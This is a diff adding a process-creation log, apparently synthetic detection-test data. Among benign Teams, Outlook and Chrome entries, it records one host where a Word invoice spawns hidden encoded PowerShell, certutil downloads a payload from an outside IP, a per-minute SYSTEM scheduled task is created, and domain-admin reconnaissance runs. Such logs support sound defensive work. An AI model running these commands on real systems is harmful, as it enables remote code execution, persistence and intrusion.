@@ -1,0 +1,38 @@
+#separator \x09
+#path	process_creation
+#fields	ts	host	user	pid	ppid	parent_image	image	command_line
+2026-11-18T13:00:05Z	WIN-ALOPEZ	corp\alopez	2001	646	C:\Windows\explorer.exe	C:\Windows\System32\notepad.exe	notepad.exe agenda.txt
+2026-11-18T13:00:13Z	WIN-ADMIN01	corp\svc_helpdesk	2080	1418	C:\Windows\explorer.exe	C:\Windows\System32\notepad.exe	notepad.exe agenda.txt
+2026-11-18T13:00:30Z	WIN-JSMITH	corp\jsmith	2109	749	C:\Windows\explorer.exe	C:\Program Files\Microsoft\Teams\current\Teams.exe	Teams.exe
+2026-11-18T13:01:07Z	WIN-JSMITH	corp\jsmith	2118	1408	C:\Windows\explorer.exe	C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE	OUTLOOK.EXE /recycle
+2026-11-18T13:01:27Z	WIN-RPATEL	corp\rpatel	2031	1253	C:\Windows\explorer.exe	C:\Program Files\Microsoft\Teams\current\Teams.exe	Teams.exe
+2026-11-18T13:01:35Z	WIN-ADMIN01	corp\svc_helpdesk	2611	812	C:\Windows\System32\svchost.exe	C:\Windows\System32\schtasks.exe	schtasks.exe /create /tn "GoogleUpdateTaskMachineCore" /tr "C:\Program Files\Google\Update\GoogleUpdate.exe /c" /sc hourly /ru SYSTEM
+2026-11-18T13:02:42Z	WIN-ADMIN01	corp\svc_helpdesk	2086	567	C:\Windows\explorer.exe	C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE	OUTLOOK.EXE /recycle
+2026-11-18T13:02:58Z	WIN-RPATEL	corp\rpatel	2039	1003	C:\Program Files\Google\Chrome\Application\chrome.exe	C:\Program Files\Google\Chrome\Application\chrome.exe	chrome.exe --type=renderer
+2026-11-18T13:03:26Z	WIN-JSMITH	corp\jsmith	2126	1495	C:\Program Files\Google\Chrome\Application\chrome.exe	C:\Program Files\Google\Chrome\Application\chrome.exe	chrome.exe --type=renderer
+2026-11-18T13:04:00Z	WIN-ALOPEZ	corp\alopez	2655	980	C:\Windows\explorer.exe	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe	powershell.exe -NoProfile -Command Get-Service | Where-Object Status -eq Running
+2026-11-18T13:04:40Z	WIN-RPATEL	corp\rpatel	2046	999	C:\Program Files\Google\Chrome\Application\chrome.exe	C:\Program Files\Google\Chrome\Application\chrome.exe	chrome.exe --type=renderer
+2026-11-18T13:05:13Z	WIN-ADMIN01	corp\svc_helpdesk	2095	853	C:\Windows\explorer.exe	C:\Windows\System32\notepad.exe	notepad.exe agenda.txt
+2026-11-18T13:05:41Z	WIN-ALOPEZ	corp\alopez	2002	1208	C:\Windows\explorer.exe	C:\Program Files\Microsoft\Teams\current\Teams.exe	Teams.exe
+2026-11-18T13:05:56Z	WIN-RPATEL	corp\rpatel	2050	1060	C:\Windows\explorer.exe	C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE	OUTLOOK.EXE /recycle
+2026-11-18T13:05:58Z	WIN-JSMITH	corp\jsmith	2127	704	C:\Program Files\Google\Chrome\Application\chrome.exe	C:\Program Files\Google\Chrome\Application\chrome.exe	chrome.exe --type=renderer
+2026-11-18T13:09:46Z	WIN-ALOPEZ	corp\alopez	2005	1235	C:\Windows\explorer.exe	C:\Windows\System32\notepad.exe	notepad.exe agenda.txt
+2026-11-18T13:09:56Z	WIN-ADMIN01	corp\svc_helpdesk	2098	1041	C:\Windows\explorer.exe	C:\Program Files\Google\Chrome\Application\chrome.exe	chrome.exe --no-startup-window
+2026-11-18T13:10:14Z	WIN-ALOPEZ	corp\alopez	2010	949	C:\Windows\System32\services.exe	C:\Windows\System32\svchost.exe	svchost.exe -k netsvcs -p
+2026-11-18T13:12:00Z	WIN-RPATEL	corp\rpatel	2056	1312	C:\Windows\explorer.exe	C:\Windows\System32\notepad.exe	notepad.exe agenda.txt
+2026-11-18T13:12:00Z	WIN-ADMIN01	corp\svc_helpdesk	2100	520	C:\Windows\explorer.exe	C:\Program Files\Microsoft\Teams\current\Teams.exe	Teams.exe
+2026-11-18T13:12:04Z	WIN-JSMITH	corp\jsmith	5120	5008	C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE	C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE	WINWORD.EXE /n "C:\Users\jsmith\Downloads\Invoice_41887.doc"
+2026-11-18T13:12:13Z	WIN-JSMITH	corp\jsmith	5180	5120	C:\Program Files\Microsoft Office\root\Office16\WINWORD.EXE	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe	powershell.exe -nop -w hidden -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkALgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAApAA==
+2026-11-18T13:12:16Z	WIN-JSMITH	corp\jsmith	5204	5180	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe	C:\Windows\System32\cmd.exe	cmd.exe /c certutil -urlcache -split -f http://203.0.113.42/update/health.bin %TEMP%\health.bin
+2026-11-18T13:12:21Z	WIN-JSMITH	corp\jsmith	5240	5180	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe	C:\Windows\System32\schtasks.exe	schtasks.exe /create /tn "UpdateHealthCheck" /tr "powershell -nop -w hidden -f %TEMP%\health.bin" /sc minute /mo 1 /ru SYSTEM
+2026-11-18T13:12:28Z	WIN-JSMITH	corp\jsmith	5262	5180	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe	C:\Windows\System32\whoami.exe	whoami /groups
+2026-11-18T13:12:32Z	WIN-JSMITH	corp\jsmith	5270	5180	C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe	C:\Windows\System32\net.exe	net.exe group "Domain Admins" /domain
+2026-11-18T13:13:23Z	WIN-RPATEL	corp\rpatel	2065	1166	C:\Program Files\Google\Chrome\Application\chrome.exe	C:\Program Files\Google\Chrome\Application\chrome.exe	chrome.exe --type=renderer
+2026-11-18T13:14:29Z	WIN-ALOPEZ	corp\alopez	2014	1163	C:\Program Files\Google\Chrome\Application\chrome.exe	C:\Program Files\Google\Chrome\Application\chrome.exe	chrome.exe --type=renderer
+2026-11-18T13:15:44Z	WIN-RPATEL	corp\rpatel	2066	1094	C:\Windows\explorer.exe	C:\Windows\System32\notepad.exe	notepad.exe agenda.txt
+2026-11-18T13:15:50Z	WIN-ALOPEZ	corp\alopez	2021	859	C:\Windows\explorer.exe	C:\Program Files\Microsoft\Teams\current\Teams.exe	Teams.exe
+2026-11-18T13:16:09Z	WIN-ADMIN01	corp\svc_helpdesk	2102	817	C:\Windows\explorer.exe	C:\Program Files\Microsoft\Teams\current\Teams.exe	Teams.exe
+2026-11-18T13:19:25Z	WIN-ADMIN01	corp\svc_helpdesk	2107	1160	C:\Windows\explorer.exe	C:\Program Files\Google\Chrome\Application\chrome.exe	chrome.exe --no-startup-window
+2026-11-18T13:21:42Z	WIN-ALOPEZ	corp\alopez	2029	945	C:\Windows\explorer.exe	C:\Program Files\Google\Chrome\Application\chrome.exe	chrome.exe --no-startup-window
+2026-11-18T13:21:56Z	WIN-RPATEL	corp\rpatel	2069	981	C:\Windows\explorer.exe	C:\Program Files\Microsoft\Teams\current\Teams.exe	Teams.exe
+2026-11-18T13:26:14Z	WIN-RPATEL	corp\rpatel	2074	788	C:\Windows\explorer.exe	C:\Program Files\Microsoft Office\root\Office16\OUTLOOK.EXE	OUTLOOK.EXE /recycle
